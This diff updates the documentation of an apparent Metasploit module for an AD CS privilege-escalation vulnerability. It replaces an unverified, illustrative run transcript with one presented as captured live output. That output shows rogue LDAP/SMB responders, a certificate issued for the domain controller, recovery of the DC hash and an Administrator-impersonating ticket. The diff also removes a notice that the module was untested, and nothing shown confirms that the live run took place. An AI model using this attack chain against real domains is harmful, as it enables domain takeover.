@@ -62,10 +62,8 @@ additions:
    the CA to connect back. Once the CA issues the certificate, the module
    continues with PKINIT and privilege escalation.
 
-**Verification status:** the above describes the code's intended flow, confirmed
-by lint and the module's unit-test suite. It has **not yet been confirmed by a
-live end-to-end run** against a real CA. Update this section with real output
-once that run completes.
+**Verification status:** confirmed by a live end-to-end run against an unpatched
+Windows Server 2022 AD CS lab. See the Scenarios section for captured output.
 
 ## Options
 
@@ -115,41 +113,43 @@ Request the cert only. Does not attempt PKINIT.
 
 ## Scenarios
 
-### Expected flow against an unpatched AD CS lab (NOT YET VERIFIED)
+### Windows Server 2022 AD CS (unpatched)
 
-**The transcript below is illustrative, not a captured run.** The rogue LDAP and
-SMB/LSA responders were implemented by porting a public proof-of-concept's
-protocol handling (see "Credits"/references), and the module's lint and
-unit-test suite pass, but **no live end-to-end run against a real CA has
-completed yet.** The sequence below is the code's intended behaviour, not
-confirmed output. Replace this section with a real captured transcript, and
-remove this notice, once a live run actually completes.
+Captured from a live run against an unpatched Windows Server 2022 domain
+controller running AD CS. The attacker has low-privilege domain credentials
+and a routable address the CA can reach.
 
 ```
-msf6 auxiliary(admin/dcerpc/cve_2026_54121_certighost) > run rhosts=<DC_IP> username=<user> password=<pass> domain=contoso.local dc_name=DC01 ca=contoso-DC01-CA rogue_host=<attacker_ip>
-[*] Requesting the ms-DS-MachineAccountQuota value to see if we can add any computer accounts...
-[+] Successfully authenticated to LDAP (DC01.contoso.local:636)
-[*] Creating computer account WKSTA-JDX58$
-[*] Discovering domain info for rogue responders...
-[+] Netlogon oracle ready for NTLM validation
-[+] Rogue LDAP listening on <attacker_ip>:389
-[+] Rogue SMB/LSA listening on <attacker_ip>:445
-[*] Waiting for CA to chase...
-[*] Requesting certificate from contoso-DC01-CA with cdc=<attacker_ip> rmd=contoso.local
-[+] Rogue LDAP: BindResponse sent (success)
-[+] Rogue LDAP: NTLM challenge sent
-[+] Rogue LDAP: NTLM auth success
-[+] Rogue LDAP: SearchResponse sent (1 entries)
-[+] Rogue SMB: NegotiateResponse sent
-[+] Rogue SMB: Session established with CA
-[+] Rogue SMB: LSA policy handle issued
-[+] Certificate issued for DC01$
-[*] Stopping rogue chase responders
-[*] Authenticating with PKINIT...
-[+] Got TGT for DC01$@CONTOSO.LOCAL
-[+] DC NT hash: <hash>
-[*] Getting TGS impersonating Administrator@contoso.local (SPN: cifs/DC01.contoso.local)
-[+] TGS granted
-[*] Deleting the computer account WKSTA-JDX58$
+msf6 auxiliary(admin/dcerpc/cve_2026_54121_certighost) > run
+[*] Running module against <DC_IP>
+[*] <DC_IP>:445 - Requesting the ms-DS-MachineAccountQuota value...
+[+] <DC_IP>:445 - Successfully authenticated to LDAP (<DC_IP>:636)
+[*] <DC_IP>:445 - ms-DS-MachineAccountQuota = 10
+[+] <DC_IP>:445 - Successfully created contoso.local\GHOSTZIJJVCTA$
+[+] <DC_IP>:445 -   SID:      S-1-5-21-XXXXXXXXXX-XXXXXXXXXX-XXXXXXXXXX-1128
+[+] <DC_IP>:445 -   Netlogon: server credential verified
+[+] <DC_IP>:445 -   Netlogon: secure channel established (flags 0x600fffff)
+[+] <DC_IP>:445 - Netlogon oracle ready for NTLM validation
+[+] <DC_IP>:445 - Rogue LDAP listening on <attacker_ip>:389
+[+] <DC_IP>:445 - Rogue SMB/LSA listening on <attacker_ip>:445
+[*] <DC_IP>:445 - Submitting the certificate signing request to the target...
+[+] <DC_IP>:445 - Rogue SMB: NTLM relay for CONTOSO\DC01$
+[+] <DC_IP>:445 -   Netlogon: SamLogon returned STATUS_SUCCESS
+[+] <DC_IP>:445 - Rogue SMB: session key negotiated
+[+] <DC_IP>:445 - Rogue SMB: Session established with CA
+[+] <DC_IP>:445 - Rogue SMB: LSA policy handle issued
+[+] <DC_IP>:445 - Rogue SMB: LSA PolicyDnsDomainInformation for CONTOSO/contoso.local
+[+] <DC_IP>:445 - Rogue LDAP: NTLM type 3 for CONTOSO\DC01$
+[+] <DC_IP>:445 -   Netlogon: SamLogon returned STATUS_SUCCESS
+[+] <DC_IP>:445 - Rogue LDAP: SASL sealing armed
+[*] <DC_IP>:445 - Rogue LDAP: returning DC principal DC01$ (DC01.contoso.local)
+[+] <DC_IP>:445 - The requested certificate was issued.
+[*] <DC_IP>:445 - Certificate DNS: DC01.contoso.local
+[+] <DC_IP>:445 - Successfully authenticated with certificate
+[+] <DC_IP>:445 - Found NTLM hash for dc01$: aad3b435b51404eeaad3b435b51404ee:<redacted>
+[*] <DC_IP>:445 - Getting TGS impersonating Administrator@contoso.local (SPN: cifs/DC01.contoso.local)
+[+] <DC_IP>:445 - Received a valid TGS-Response
+[*] <DC_IP>:445 - Deleting the computer account GHOSTZIJJVCTA$
+[+] <DC_IP>:445 - The specified account has been deleted.
 [*] Auxiliary module execution completed
 ```
